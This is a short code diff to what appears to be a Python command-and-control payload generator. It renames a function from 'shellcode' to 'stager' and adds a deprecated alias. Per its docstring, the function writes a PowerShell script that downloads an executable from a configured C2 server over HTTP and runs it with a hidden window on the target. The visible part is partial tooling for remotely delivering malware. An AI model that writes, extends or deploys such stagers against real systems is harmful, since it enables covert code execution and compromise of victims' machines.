@@ -72,9 +72,13 @@ def generate_payload(
     return output_path
 
 
-def generate_ps_shellcode(c2_config: dict, output_file: str = "payload.ps1") -> str:
-    """Generate a PowerShell one-liner that downloads and executes the client.
-    This is a minimal stager — the real Python client needs to be hosted somewhere."""
+def generate_ps_stager(c2_config: dict, output_file: str = "payload.ps1") -> str:
+    """Generate a PowerShell script that downloads and executes the client.
+
+    This is a **stager**, not shellcode: it contains no position-independent code
+    and no in-memory loading. It fetches an EXE over HTTP and runs it. The real
+    Python client has to be hosted somewhere reachable by the target.
+    """
 
     server = c2_config.get("c2_server", "10.0.0.1")
     port = c2_config.get("port", 80)
@@ -90,3 +94,10 @@ Start-Process -FilePath $output -WindowStyle Hidden
         f.write(ps_script.strip())
 
     return output_file
+
+
+# Deprecated: the old name claimed this was shellcode. Kept so existing scripts
+# do not break; use generate_ps_stager().
+def generate_ps_shellcode(c2_config: dict, output_file: str = "payload.ps1") -> str:
+    """Deprecated alias for generate_ps_stager()."""
+    return generate_ps_stager(c2_config, output_file)
